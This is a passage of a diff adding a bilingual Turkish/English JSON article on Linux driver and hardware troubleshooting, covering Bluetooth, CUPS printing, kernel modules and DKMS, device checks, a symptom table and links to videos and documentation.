+                  "Try another port, enable Wireless/WLAN in BIOS, inspect lspci -nnk output."
+                ],
+                [
+                  "Card present, no interface",
+                  "Missing firmware or driver module not loading.",
+                  "Read the firmware line in dmesg, update linux-firmware; inspect modprobe output."
+                ],
+                [
+                  "Soft blocked: yes",
+                  "Airplane mode, keyboard shortcut, or software lock.",
+                  "sudo rfkill unblock wifi; enable the NetworkManager radio with nmcli radio wifi on."
+                ],
+                [
+                  "Connected but no internet",
+                  "DNS, routing, or VPN issue.",
+                  "Check ip route, resolvectl status, and nmcli connection show outputs."
+                ],
+                [
+                  "Connection keeps dropping",
+                  "Power saving or driver bug.",
+                  "Set wifi.powersave 2; check dmesg for firmware reset errors."
+                ],
+                [
+                  "Very slow speed",
+                  "Weak signal, crowded 2.4 GHz, or low link rate.",
+                  "Check iw dev wlan0 link and nmcli device wifi list for signal/channel; try the 5 GHz band."
+                ]
+              ]
+            }
+          }
+        ]
+      },
+      {
+        "id": "bluetooth",
+        "icon": "share-2",
+        "title": {
+          "tr": "Bluetooth: BlueZ, eşleştirme, ses kulaklıkları ve firmware",
+          "en": "Bluetooth: BlueZ, pairing, audio headsets, and firmware"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Linux'ta Bluetooth yığını BlueZ'dir ve arka planda bluetooth.service çalışır. Sorun gidermeye servis durumu, rfkill ve denetleyici görünürlüğüyle başlayın: 'bluetoothctl list' çıktısı boşsa denetleyici ya kapalıdır ya da firmware/sürücü yüklenmemiştir. Kulaklık gibi ses aygıtlarında eşleştirme tek başına yetmez; PipeWire/WirePlumber veya PulseAudio tarafında ses profilinin doğru seçilmesi gerekir. A2DP yüksek kalite profili yerine HSP/HFP takılıp kalıyorsa codec ve profil ayarlarını kontrol edin.",
+              "en": "The Bluetooth stack on Linux is BlueZ and bluetooth.service runs in the background. Start troubleshooting with service status, rfkill, and controller visibility: if 'bluetoothctl list' is empty, the controller is either powered off or firmware/driver did not load. For audio devices such as headphones, pairing alone is not enough; the audio profile must be selected correctly in PipeWire/WirePlumber or PulseAudio. If the device stays on HSP/HFP instead of the high-quality A2DP profile, check codec and profile settings."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Bluetooth teşhisi ve eşleştirme",
+              "en": "Bluetooth diagnostics and pairing"
+            },
+            "text": "# Service, radio, and controller state\nsystemctl status bluetooth --no-pager\nrfkill list bluetooth\nsudo rfkill unblock bluetooth\nbluetoothctl list\nbluetoothctl show\n\n# Interactive pairing session\nbluetoothctl\n# power on\n# agent on\n# default-agent\n# scan on\n# pair AA:BB:CC:DD:EE:FF\n# trust AA:BB:CC:DD:EE:FF\n# connect AA:BB:CC:DD:EE:FF\n# quit\n\n# Kernel messages about the Bluetooth controller and firmware\nsudo dmesg -T | grep -iE 'bluetooth|btusb|btintel|firmware' | tail -30\n\n# Restart the service and reload the module (example: btusb)\nsudo systemctl restart bluetooth\nsudo modprobe -r btusb && sudo modprobe btusb\n\n# Audio side: list cards and active profiles (PipeWire)\nwpctl status | head -40\npactl list cards short 2>/dev/null || true",
+            "note": {
+              "tr": "Eşleştirme sırasında 'AuthenticationFailed' veya 'ConnectionRefused' alırsanız cihazı kulaklık tarafında da eşleştirmeden kaldırıp yeniden deneyin. Dual-boot sistemlerde Windows'un hızlı başlatma (Fast Startup) özelliği Bluetooth donanımını yarım bırakabilir; Windows'ta tam kapatma yapın veya Fast Startup'ı kapatın.",
+              "en": "If pairing returns 'AuthenticationFailed' or 'ConnectionRefused', remove the pairing on the headset side and try again. On dual-boot systems Windows Fast Startup can leave the Bluetooth hardware in a half-initialised state; fully shut down Windows or disable Fast Startup."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Ses kulaklığı bağlanıyor ama ses gelmiyorsa önce 'wpctl status' veya 'pactl list sinks' çıktısında çıkış aygıtının seçili olduğundan emin olun. A2DP profilini seçmek için 'pactl set-card-profile <kart> a2dp-sink' kullanılabilir; PipeWire'da qpwgraph veya pavucontrol grafik araçları da işe yarar. Bluetooth adaptörü hiç bulunmuyorsa USB Bluetooth adaptörlerinin çoğu tak-çalıştır çalışır; dizüstülerde ise BIOS'ta Bluetooth'un açık olduğundan ve firmware paketlerinin güncel olduğundan emin olun.",
+              "en": "If an audio headset connects but produces no sound, first confirm in 'wpctl status' or 'pactl list sinks' that the output device is selected. To choose the A2DP profile use 'pactl set-card-profile <card> a2dp-sink'; graphical tools such as qpwgraph or pavucontrol also help with PipeWire. If no adapter is found at all, most USB Bluetooth dongles are plug-and-play; on laptops make sure Bluetooth is enabled in BIOS and firmware packages are current."
+            }
+          }
+        ]
+      },
+      {
+        "id": "printers-and-scanners",
+        "icon": "printer",
+        "title": {
+          "tr": "Yazıcı ve tarayıcı: CUPS, driverless IPP, HPLIP ve ağ keşfi",
+          "en": "Printers and scanners: CUPS, driverless IPP, HPLIP, and network discovery"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Linux'ta yazdırma CUPS (Common UNIX Printing System) tarafından yönetilir ve modern ağ yazıcılarının çoğu IPP Everywhere/AirPrint standardı sayesinde ek sürücü gerektirmeden çalışır. Yerel USB yazıcılarda CUPS, Gutenprint veya üretici sürücüsü (örneğin HP için HPLIP) gerekebilir. Tarayıcılar ise SANE çerçevesini kullanır. Yazıcı eklenmiyorsa önce cups.service'in çalışıp çalışmadığını, yazıcının aynı ağda görünüp görünmediğini ve 631 (CUPS) ile 5353 (mDNS/Avahi) portlarının güvenlik duvarında açık olduğunu kontrol edin.",
+              "en": "Printing on Linux is managed by CUPS (Common UNIX Printing System), and most modern network printers work without extra drivers thanks to the IPP Everywhere/AirPrint standard. Local USB printers may need CUPS, Gutenprint, or a vendor driver (for example HPLIP for HP). Scanners use the SANE framework. If a printer cannot be added, first check whether cups.service is running, whether the printer is visible on the same network, and whether ports 631 (CUPS) and 5353 (mDNS/Avahi) are open in the firewall."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "CUPS ve yazıcı kurulumu",
+              "en": "CUPS and printer setup"
+            },
+            "text": "# Install the printing stack and useful drivers/tools\nsudo apt install -y cups cups-client cups-browsed printer-driver-all system-config-printer\n# HP devices: sudo apt install -y hplip hplip-gui\n# Scanners: sudo apt install -y sane-utils simple-scan\n\n# Enable the service and check its status\nsudo systemctl enable --now cups\nsystemctl status cups --no-pager\n\n# Discover printers on the network and list available drivers\nlpinfo -v\nlpinfo -m | head -30\navahi-browse -art 2>/dev/null | grep -i printer | head -20\n\n# Add a driverless network printer (IPP Everywhere) over its IP address\nsudo lpadmin -p OfficePrinter -E -v ipp://192.168.1.50/ipp/print -m everywhere\nsudo lpadmin -d OfficePrinter\nlpstat -t\nlpoptions -p OfficePrinter -l | head -20\n\n# Print a test page and open the web interface locally\nlp -d OfficePrinter /usr/share/cups/data/testprint 2>/dev/null || echo \"Test page\" | lp -d OfficePrinter",
+            "note": {
+              "tr": "lpadmin ile eklenen yazıcı adı OfficePrinter örnektir; kendi yazıcınızın IP'sini ve adını kullanın. Web arayüzüne http://localhost:631 adresinden erişebilirsiniz; yazıcı ekleme işini grafik arayüzden yapmak isteyenler system-config-printer veya dağıtımın ayarlar uygulamasını kullanabilir.",
+              "en": "OfficePrinter in the lpadmin command is an example; use your own printer's IP and name. The web interface is available at http://localhost:631; those who prefer a GUI can use system-config-printer or their distribution's settings app."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Yazdırma kuyruğunda işler takılıyorsa 'cancel -a' ile kuyruğu temizleyip 'systemctl restart cups' çalıştırın; yazıcı 'paused' durumundaysa 'cupsenable <yazici>' ile yeniden etkinleştirin. Tarayıcı algılanmıyorsa 'scanimage -L' çıktısına bakın; HP cihazlarda hplip, Canon/Epson gibi cihazlarda resmî sürücü paketleri gerekebilir. Ağ yazıcısı ping'e yanıt vermiyorsea IP adresi değişmiş olabilir; yazıcıya sabit IP rezervasyonu vermek bu sorunu kalıcı olarak çözer.",
+              "en": "If print jobs get stuck in the queue, clear it with 'cancel -a' and run 'systemctl restart cups'; if the printer is 'paused', re-enable it with 'cupsenable <printer>'. If no scanner is detected, check 'scanimage -L'; HP devices may need hplip and some Canon/Epson devices need official driver packages. If a network printer does not answer ping, its IP address may have changed; reserving a fixed IP in the router fixes this permanently."
+            }
+          }
+        ]
+      },
+      {
+        "id": "kernel-modules-and-firmware",
+        "icon": "package",
+        "title": {
+          "tr": "Kernel modülleri: modprobe, blacklist, DKMS, initramfs ve Secure Boot imzası",
+          "en": "Kernel modules: modprobe, blacklist, DKMS, initramfs, and Secure Boot signing"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Kernel modülleri çalışan çekirdeğe sonradan yüklenebilen sürücü parçalarıdır. 'lsmod' yüklü modülleri, 'modinfo' bir modülün sürümünü, parametrelerini ve bağımlılıklarını gösterir. Geçici olarak modül yüklemek için 'sudo modprobe moduladi', kaldırmak için 'sudo modprobe -r moduladi' kullanılır. Kalıcı ayarlar /etc/modprobe.d/*.conf dosyalarına yazılır: 'options moduladi parametre=deger' ile parametre verilir, 'blacklist moduladi' ile bir modülün otomatik yüklenmesi engellenir. Çekirdek güncellemesinde modülün önce yüklenmesi gerekiyorsa modül adı /etc/modules-load.d/ altındaki bir dosyaya yazılır ve initramfs yeniden oluşturulur.",
+              "en": "Kernel modules are driver pieces that can be loaded into the running kernel later. 'lsmod' lists loaded modules while 'modinfo' shows a module's version, parameters, and dependencies. Load a module temporarily with 'sudo modprobe modulename' and remove it with 'sudo modprobe -r modulename'. Persistent settings go into /etc/modprobe.d/*.conf files: 'options modulename param=value' passes parameters and 'blacklist modulename' prevents auto-loading. If a module must load early during boot, list its name under /etc/modules-load.d/ and rebuild the initramfs."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Modül yükleme, parametre ve kalıcı ayar örnekleri",
+              "en": "Examples of module loading, parameters, and persistent settings"
+            },
+            "text": "# Inspect modules and their parameters\nlsmod | grep -E 'iwlwifi|nvidia|btusb'\nmodinfo iwlwifi | head -30\nmodinfo -p iwlwifi | head -30\n\n# Load/unload a module and check the result\nsudo modprobe iwlwifi\nsudo modprobe -r iwlwifi\ndmesg | tail -20\n\n# Persistent parameters or blacklist: /etc/modprobe.d/99-hardware.conf\n# options iwlwifi power_save=0 bt_coex_active=0\n# blacklist nouveau\n# options nouveau modeset=0\n\n# Load a module at boot: /etc/modules-load.d/hardware.conf\n# vfio\n# vfio_pci\n\n# Rebuild initramfs and update module dependency index\n# Debian/Ubuntu:\nsudo update-initramfs -u -k all && sudo depmod -a\n# Fedora/RHEL: sudo dracut -f --regenerate-all\n# Arch Linux: sudo mkinitcpio -P\n\n# DKMS modules (out-of-tree drivers such as Realtek or NVIDIA)\ndkms status\nsudo dkms autoinstall 2>/dev/null || true",
+            "note": {
+              "tr": "Bir modül 'Unknown symbol' veya 'module verification failed' hatası veriyorsa sürüm uyumsuzluğu ya da Secure Boot imza sorunu olabilir. blacklist yalnızca udev tabanlı otomatik yüklemeyi engeller; modül başka bir modül tarafından bağımlılık olarak isteniyorsa yine yüklenebilir. Kalıcı ayarları değiştirdikten sonra yeniden başlatmadan önce 'sudo modprobe -r' ve 'sudo modprobe' ile test edin.",
+              "en": "If a module reports 'Unknown symbol' or 'module verification failed', suspect a version mismatch or a Secure Boot signing problem. A blacklist only blocks udev-based auto-loading; if another module pulls it in as a dependency it can still load. After changing persistent settings, test with 'sudo modprobe -r' and 'sudo modprobe' before rebooting."
+            }
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Secure Boot açıkken dışarıdan gelen (out-of-tree) modüllerin imzalı olması gerekir. NVIDIA ve bazı Wi-Fi sürücüleri DKMS ile yerel olarak derlenir; imzasız modüller 'Key was rejected by service' hatasıyla reddedilir. Çözüm ya Secure Boot'u kapatmak ya da modülü MOK anahtarıyla imzalamaktır. DKMS paketleri çekirdek her güncellendiğinde yeniden derlenir; 'dkms status' ile derlemenin başarılı olduğunu doğrulayın, linux-headers paketinin yüklü olduğundan emin olun. Kernel loglarında 'firmware: failed to load' görürseniz ilgili firmware paketini (linux-firmware, firmware-iwlwifi, firmware-realtek, firmware-brcm80211) kurun.",
+              "en": "With Secure Boot enabled, out-of-tree modules must be signed. NVIDIA and some Wi-Fi drivers are compiled locally with DKMS; unsigned modules are rejected with 'Key was rejected by service'. The fix is either disabling Secure Boot or signing the module with a MOK key. DKMS packages rebuild on every kernel update; confirm the build succeeded with 'dkms status' and make sure linux-headers is installed. If the kernel log says 'firmware: failed to load', install the matching firmware package (linux-firmware, firmware-iwlwifi, firmware-realtek, firmware-brcm80211)."
+            }
+          }
+        ]
+      },
+      {
+        "id": "other-devices",
+        "icon": "hard-drive",
+        "title": {
+          "tr": "Diğer aygıtlar: ses, webcam, depolama, güç ve sensörler",
+          "en": "Other devices: audio, webcam, storage, power, and sensors"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Aynı teşhis yaklaşımı diğer donanımlarda da işe yarar. Ses aygıtları için 'aplay -l' ve 'wpctl status' çıktısına, webcam için 'v4l2-ctl --list-devices' ve 'ls /dev/video*' çıktısına, depolama için 'lsblk -f' ve 'smartctl' sonuçlarına, sensörler için 'sensors' komutuna bakın. USB aygıtları bağlanıp hemen kayboluyorsa dmesg'deki USB reset veya güç hatası mesajlarına dikkat edin; USB hub'ları ve uzatma kabloları yetersiz güç nedeniyle kopmalara yol açabilir. Güç yönetimiyle ilgili sorunlarda TLP, powertop veya dağıtımın güç profili ayarlarını geçici olarak devre dışı bırakıp test edin.",
+              "en": "The same diagnostic approach works for other hardware. For audio devices check 'aplay -l' and 'wpctl status'; for webcams check 'v4l2-ctl --list-devices' and 'ls /dev/video*'; for storage check 'lsblk -f' and 'smartctl' results; for sensors run 'sensors'. If USB devices connect and immediately disappear, watch for USB reset or power error messages in dmesg; USB hubs and extension cables can cause disconnects due to insufficient power. For power-management issues, temporarily disable TLP, powertop, or your distribution's power profile and test."
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Ses, webcam, depolama ve sensör kontrolleri",
+              "en": "Audio, webcam, storage, and sensor checks"
+            },
+            "text": "# Audio devices (ALSA and PipeWire)\naplay -l\nwpctl status | head -40\n\n# Webcam: which devices exist and supported formats\nls -l /dev/video* 2>/dev/null || true\nv4l2-ctl --list-devices 2>/dev/null || true\nv4l2-ctl --list-formats-ext 2>/dev/null | head -30\n\n# Storage: partitions, SMART health, and recent I/O errors\nlsblk -f\nsudo smartctl -H /dev/sdX\nsudo smartctl -a /dev/sdX | grep -Ei 'Reallocated|Pending|Uncorrectable|Temperature'\nsudo dmesg -T | grep -iE 'ata|nvme|usb|i/o error|reset' | tail -30\n\n# Sensors and power information (install lm-sensors first)\nsensors 2>/dev/null | head -30\nupower -d 2>/dev/null | head -20 || true",
+            "note": {
+              "tr": "SMART değerlerinde Reallocated_Sector_Ct veya Pending_Sector artıyorsa disk değiştirme zamanı gelmiş olabilir; önce yedek alın. Webcam görüntü vermiyorsa başka bir uygulamada (örneğin guvcview veya ffplay /dev/video0) test edin; sorun uygulama ayarı mı yoksa sürücü mü olduğunu ayırt edin.",
+              "en": "If SMART values such as Reallocated_Sector_Ct or Pending_Sector are increasing, it may be time to replace the disk; back up first. If the webcam shows no picture, test it in another application (for example guvcview or ffplay /dev/video0) to separate an application setting from a driver problem."
+            }
+          }
+        ]
+      },
+      {
+        "id": "troubleshooting",
+        "icon": "bug",
+        "title": {
+          "tr": "Sorun giderme tablosu: siyah ekran, algılanmayan donanım ve kararsız sistem",
+          "en": "Troubleshooting table: black screens, undetected hardware, and unstable systems"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Aşağıdaki tablo bu rehberdeki konuların sık görülen belirtilerini özetler. Her satırda önce hatanın hangi katmanda olduğunu doğrulayın; loglarda 'firmware', 'module', 'driver' veya 'permission' kelimelerini arayın. Çözemezseniz sorunu yeniden üretme adımları, komut çıktıları, çekirdek sürümü ve dağıtım bilgisiyle birlikte toplayın; bu bilgiler olmadan yapılan öneriler tahminden öteye geçmez.",
+              "en": "The table below summarizes common symptoms of the topics in this guide. For each row, first confirm which layer the error is in; search logs for words such as 'firmware', 'module', 'driver', or 'permission'. If you cannot solve it, collect reproduction steps, command output, kernel version, and distribution details; advice without this information is guesswork."
+            }
+          },
+          {
+            "type": "table",
+            "headers": {
+              "tr": [
+                "Belirti",
+                "Olası neden",
+                "İlk çözüm"
+              ],
+              "en": [
+                "Symptom",
+                "Likely cause",
+                "First fix"
+              ]
+            },
+            "rows": {
+              "tr": [
+                [
+                  "NVIDIA kurulumundan sonra siyah ekran",
+                  "Yanlış sürücü dalı, Secure Boot imzası veya nouveau çakışması.",
+                  "TTY'ye geçin, dmesg -k ve nvidia-smi çıktısına bakın; gerekirse nvidia paketlerini kaldırıp eski çekirdeği açın."
+                ],
+                [
+                  "Wi-Fi kartı hiç görünmüyor",
+                  "Donanım/BIOS kapalı, USB portu veya güç yetersizliği.",
+                  "lspci/lsusb, rfkill list ve BIOS Wireless ayarını kontrol edin; başka port deneyin."
+                ],
+                [
+                  "Wi-Fi görünüyor ama arayüz yok",
+                  "Firmware eksik veya modül yüklenmiyor.",
+                  "linux-firmware paketini güncelleyin; dmesg'deki hata satırını ve modprobe çıktısını inceleyin."
+                ],
+                [
+                  "Bluetooth eşleşmiyor",
+                  "Servis kapalı, soft-block veya eski eşleştirme kaydı.",
+                  "systemctl restart bluetooth, rfkill unblock bluetooth, bluetoothctl remove ile kaydı silin."
+                ],
+                [
+                  "Yazıcı eklenmiyor",
+                  "CUPS kapalı, ağ izolasyonu veya yanlış sürücü.",
+                  "systemctl status cups, lpinfo -v, aynı ağdan ping ve 631/5353 portlarını kontrol edin."
+                ],
+                [
+                  "Modül yüklenmiyor: unknown symbol",
+                  "Çekirdek/sürücü sürüm uyumsuzluğu veya başlık paketi eksik.",
+                  "linux-headers kurun, DKMS'i yeniden derleyin, depmod -a ve update-initramfs çalıştırın."
+                ],
+                [
+                  "Ses aygıtı yok",
+                  "PipeWire/PulseAudio servisi durmuş veya aygıt seçili değil.",
+                  "wpctl status, systemctl --user status pipewire, aplay -l çıktılarını kontrol edin."
+                ],
+                [
+                  "Sistem uykuya geçince donuyor",
+                  "Sürücü veya firmware güç yönetimi hatası.",
+                  "Çekirdek günlüğünde suspend/resume satırlarına bakın, BIOS/firmware güncelleyin, test için TLP'yi kapatın."
+                ]
+              ],
+              "en": [
+                [
+                  "Black screen after NVIDIA install",
+                  "Wrong driver branch, Secure Boot signature, or nouveau conflict.",
+                  "Switch to a TTY, check dmesg -k and nvidia-smi; if needed remove nvidia packages and boot the previous kernel."
+                ],
+                [
+                  "Wi-Fi card not visible at all",
+                  "Hardware/BIOS disabled, USB port, or insufficient power.",
+                  "Check lspci/lsusb, rfkill list, and BIOS Wireless settings; try another port."
+                ],
+                [
+                  "Wi-Fi visible but no interface",
+                  "Missing firmware or module not loading.",
+                  "Update linux-firmware; inspect the error line in dmesg and modprobe output."
+                ],
+                [
+                  "Bluetooth will not pair",
+                  "Service stopped, soft-blocked, or stale pairing record.",
+                  "systemctl restart bluetooth, rfkill unblock bluetooth, remove the record with bluetoothctl remove."
+                ],
+                [
+                  "Printer cannot be added",
+                  "CUPS stopped, network isolation, or wrong driver.",
+                  "Check systemctl status cups, lpinfo -v, ping from the same network, and ports 631/5353."
+                ],
+                [
+                  "Module fails: unknown symbol",
+                  "Kernel/driver version mismatch or missing headers.",
+                  "Install linux-headers, rebuild DKMS, run depmod -a and update-initramfs."
+                ],
+                [
+                  "No audio device",
+                  "PipeWire/PulseAudio service stopped or device not selected.",
+                  "Check wpctl status, systemctl --user status pipewire, and aplay -l."
+                ],
+                [
+                  "Freeze after suspend",
+                  "Driver or firmware power-management bug.",
+                  "Read suspend/resume lines in the kernel log, update BIOS/firmware, disable TLP for testing."
+                ]
+              ]
+            }
+          },
+          {
+            "type": "code",
+            "label": {
+              "tr": "Destek için bilgi toplama",
+              "en": "Collecting information for support"
+            },
+            "text": "# Create a small diagnostic bundle (redact sensitive data before sharing)\n{\n  echo \"=== uname ===\"; uname -a\n  echo \"=== os-release ===\"; cat /etc/os-release\n  echo \"=== pci ===\"; lspci -nnk\n  echo \"=== usb ===\"; lsusb\n  echo \"=== rfkill ===\"; rfkill list\n  echo \"=== modules ===\"; lsmod\n  echo \"=== dmesg errors ===\"; sudo dmesg -T --level=err,warn | tail -100\n} > ~/diagnostic.txt 2>&1\nwc -l ~/diagnostic.txt",
+            "note": {
+              "tr": "Bu dosyayı paylaşmadan önce Wi-Fi ağ adlarını, seri numaralarını ve IP adreslerini gözden geçirip temizleyin. Bir forumda veya hata kaydında dağıtım sürümü, çekirdek sürümü ve tam hata mesajını belirtmek çözümü hızlandırır.",
+              "en": "Before sharing this file, review and redact Wi-Fi network names, serial numbers, and IP addresses. In a forum or bug report, stating the distribution version, kernel version, and exact error message speeds up the fix."
+            }
+          }
+        ]
+      },
+      {
+        "id": "checklist-and-next-steps",
+        "icon": "check",
+        "title": {
+          "tr": "Kontrol listesi ve sonraki adımlar",
+          "en": "Checklist and next steps"
+        },
+        "blocks": [
+          {
+            "type": "checklist",
+            "items": [
+              {
+                "tr": "Her değişiklik öncesi yedek ve mümkünse Timeshift/Btrfs anlık görüntüsü alındı.",
+                "en": "A backup and, where possible, a Timeshift/Btrfs snapshot were taken before every change."
+              },
+              {
+                "tr": "Aygıt lspci/lsusb çıktısında görünüyor; bağlı sürücü ve firmware durumu dmesg'den doğrulandı.",
+                "en": "The device appears in lspci/lsusb; the bound driver and firmware state were verified in dmesg."
+              },
+              {
+                "tr": "NVIDIA sürücüsü dağıtımın önerdiği yöntemle kuruldu; Secure Boot/MOK ve nvidia-smi kontrol edildi.",
+                "en": "The NVIDIA driver was installed with the distribution's recommended method; Secure Boot/MOK and nvidia-smi were checked."
+              },
+              {
+                "tr": "Wi-Fi için rfkill, firmware, sürücü modülü ve NetworkManager katmanları sırayla incelendi.",
+                "en": "For Wi-Fi, rfkill, firmware, driver module, and NetworkManager layers were checked in order."
+              },
+              {
+                "tr": "Bluetooth servisi çalışıyor; eşleştirme ve ses profili (A2DP) doğrulandı.",
+                "en": "The Bluetooth service is running; pairing and audio profile (A2DP) were verified."
+              },
+              {
+                "tr": "Yazıcı CUPS üzerinden eklendi, test sayfası yazdırıldı; tarayıcı SANE ile kontrol edildi.",
+                "en": "The printer was added through CUPS and a test page printed; the scanner was checked with SANE."
+              },
+              {
+                "tr": "Kalıcı modül ayarları /etc/modprobe.d ve /etc/modules-load.d altında belgelendi; initramfs güncellendi.",
+                "en": "Persistent module settings are documented under /etc/modprobe.d and /etc/modules-load.d; initramfs was updated."
+              },
+              {
+                "tr": "Sorun çözülmezse tanılama paketi (dağıtım, çekirdek, dmesg, lspci -nnk) hazırlandı.",
+                "en": "If the issue persists, a diagnostic bundle (distribution, kernel, dmesg, lspci -nnk) was prepared."
+              }
+            ]
+          },
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sürücüler ve donanım sorun giderme, medya üretimi ve sanallaştırma rehberlerinin de temelidir. GPU passthrough yapacaksanız KVM/QEMU rehberine, ses ve video üretim araçlarını kuracaksanız Linux medya üretimi rehberine, değişikliklerden önce sisteminizi korumak için yedekleme rehberine göz atın.",
+              "en": "Drivers and hardware troubleshooting also underpin the media production and virtualization guides. See the KVM/QEMU guide if you plan GPU passthrough, the Linux media production guide for setting up audio and video tools, and the backup guide to protect your system before changes."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "/articles/linux-desktop-audio-video-production/",
+                "external": false,
+                "label": "Linux Masaüstünde Ses, Video ve Detaylı Üretim",
+                "text": {
+                  "tr": "PipeWire, OBS, DaVinci Resolve ve Blender kurulumuna geçin.",
+                  "en": "Move on to setting up PipeWire, OBS, DaVinci Resolve, and Blender."
+                }
+              },
+              {
+                "href": "/articles/linux-backup-and-data-recovery/",
+                "external": false,
+                "label": "Linux'ta Yedekleme ve Veri Kurtarma",
+                "text": {
+                  "tr": "Değişikliklerden önce anlık görüntü ve yedek alın.",
+                  "en": "Take snapshots and backups before making changes."
+                }
+              }
+            ],
+            "title": {
+              "tr": "İlgili rehberler",
+              "en": "Related guides"
+            }
+          }
+        ]
+      },
+      {
+        "id": "video-resources",
+        "icon": "clapperboard",
+        "title": {
+          "tr": "Video kaynakları ve resmî belgeler",
+          "en": "Video sources and official documentation"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Yazılı adımları görsel olarak takip etmek isterseniz aşağıdaki iki videoyu kullanabilirsiniz. İlk video İngilizce olarak Linux'ta Wi-Fi ve sürücü sorunlarını adım adım inceler; ikinci video Türkçe olarak NVIDIA ekran kartını tanıma ve doğru sürücüyü seçmeyi uygulamalı gösterir. Ek videolarda ise İngilizce yazıcı/CUPS kurulumu ve Türkçe AMD/NVIDIA sürücü anlatımı bulunur.",
+              "en": "Use the two videos below if you want to follow the steps visually. The first examines Wi-Fi and driver troubleshooting on Linux step by step in English; the second shows identifying your NVIDIA card and choosing the right driver in Turkish. The extra videos cover printer/CUPS setup in English and AMD/NVIDIA drivers in Turkish."
+            }
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "nd38CVgSsMI",
+                "url": "https://www.youtube.com/watch?v=nd38CVgSsMI",
+                "title": {
+                  "tr": "How To Get WiFi Working On Linux - Simple Troubleshooting Guide",
+                  "en": "How To Get WiFi Working On Linux - Simple Troubleshooting Guide"
+                },
+                "source": {
+                  "tr": "Learn Linux TV (İngilizce)",
+                  "en": "Learn Linux TV (English)"
+                },
+                "description": {
+                  "tr": "Linux'ta Wi-Fi kartını tanıma, sürücü ve firmware sorunlarını okuma ve bağlantıyı düzeltme adımlarını gösterir.",
+                  "en": "Shows identifying the Wi-Fi card, reading driver and firmware errors, and fixing the connection on Linux."
+                }
+              },
+              {
+                "id": "M8jlVfamtVs",
+                "url": "https://www.youtube.com/watch?v=M8jlVfamtVs",
+                "title": {
+                  "tr": "Linux'ta Nvidia Sürücüsü: Ekran Kartını Bul, Doğru Sürümü Seç (Uygulamalı)",
+                  "en": "Linux'ta Nvidia Sürücüsü: Ekran Kartını Bul, Doğru Sürümü Seç (Uygulamalı)"
+                },
+                "source": {
+                  "tr": "Serdar Tavukçu (Türkçe)",
+                  "en": "Serdar Tavukçu (Turkish)"
+                },
+                "description": {
+                  "tr": "Ekran kartı modelini tespit etmeyi ve Linux'ta doğru NVIDIA sürücüsünü seçmeyi uygulamalı anlatır.",
+                  "en": "A hands-on guide to detecting your graphics card model and choosing the right NVIDIA driver on Linux."
+                }
+              }
+            ]
+          },
+          {
+            "type": "videos",
+            "items": [
+              {
+                "id": "En2DJAMpwmY",
+                "url": "https://www.youtube.com/watch?v=En2DJAMpwmY",
+                "title": {
+                  "tr": "Installing Printers in Linux | CUPS, Printing, and Scanning",
+                  "en": "Installing Printers in Linux | CUPS, Printing, and Scanning"
+                },
+                "source": {
+                  "tr": "Chris Titus Tech (İngilizce)",
+                  "en": "Chris Titus Tech (English)"
+                },
+                "description": {
+                  "tr": "CUPS ile yazıcı eklemeyi, yazdırmayı ve taramayı Linux'ta uygulamalı gösterir.",
+                  "en": "A hands-on look at adding printers, printing, and scanning with CUPS on Linux."
+                }
+              },
+              {
+                "id": "9R5trWgwnig",
+                "url": "https://www.youtube.com/watch?v=9R5trWgwnig",
+                "title": {
+                  "tr": "Linux'ta ekran kartı sürücüsünü nasıl yükleriz? Yüklemeli miyiz? Amd ve Nvidia hakkında.",
+                  "en": "Linux'ta ekran kartı sürücüsünü nasıl yükleriz? Yüklemeli miyiz? Amd ve Nvidia hakkında."
+                },
+                "source": {
+                  "tr": "SancakAlp (Türkçe)",
+                  "en": "SancakAlp (Turkish)"
+                },
+                "description": {
+                  "tr": "AMD ve NVIDIA ekran kartı sürücülerinin Linux'ta nasıl kurulacağını ve nelere dikkat edileceğini anlatır.",
+                  "en": "Explains how to install AMD and NVIDIA graphics drivers on Linux and what to watch out for."
+                }
+              }
+            ],
+            "title": {
+              "tr": "Ek videolar",
+              "en": "Extra videos"
+            },
+            "text": {
+              "tr": "Wi-Fi ve yazıcı tarafını derinleştirmek için ilk iki video, ekran kartı sürücüsü seçimi için ikinci bölümdeki videolar faydalıdır.",
+              "en": "The first pair deepens Wi-Fi and printing, while the second pair helps with choosing graphics card drivers."
+            }
+          }
+        ]
+      },
+      {
+        "id": "additional-resources",
+        "icon": "link",
+        "title": {
+          "tr": "Ek kaynaklar ve güvenilir bağlantılar",
+          "en": "Additional resources and trusted links"
+        },
+        "blocks": [
+          {
+            "type": "p",
+            "text": {
+              "tr": "Sürücü kurulumları, modül parametreleri ve aygıt sorunları için aşağıdaki sekiz güvenilir kaynağı kullanın. NVIDIA, Wi-Fi, Bluetooth, yazıcı ve kernel modülleri hakkında en güncel ve ayrıntılı bilgiler resmî dağıtım belgeleri ile Arch Wiki gibi topluluk kaynaklarında bulunur.",
+              "en": "Use the eight trusted resources below for driver installations, module parameters, and device problems. The most current and detailed information on NVIDIA, Wi-Fi, Bluetooth, printers, and kernel modules is in official distribution documentation and community references such as the Arch Wiki."
+            }
+          },
+          {
+            "type": "links",
+            "items": [
+              {
+                "href": "https://wiki.archlinux.org/title/NVIDIA",
+                "external": true,
+                "label": "Arch Wiki — NVIDIA",
+                "text": {
+                  "tr": "NVIDIA sürücü dalları, Wayland, PRIME, Secure Boot ve sorun giderme notları.",
+                  "en": "NVIDIA driver branches, Wayland, PRIME, Secure Boot, and troubleshooting notes."
+                }
+              },
+              {
+                "href": "https://wiki.archlinux.org/title/Network_configuration/Wireless",
+                "external": true,
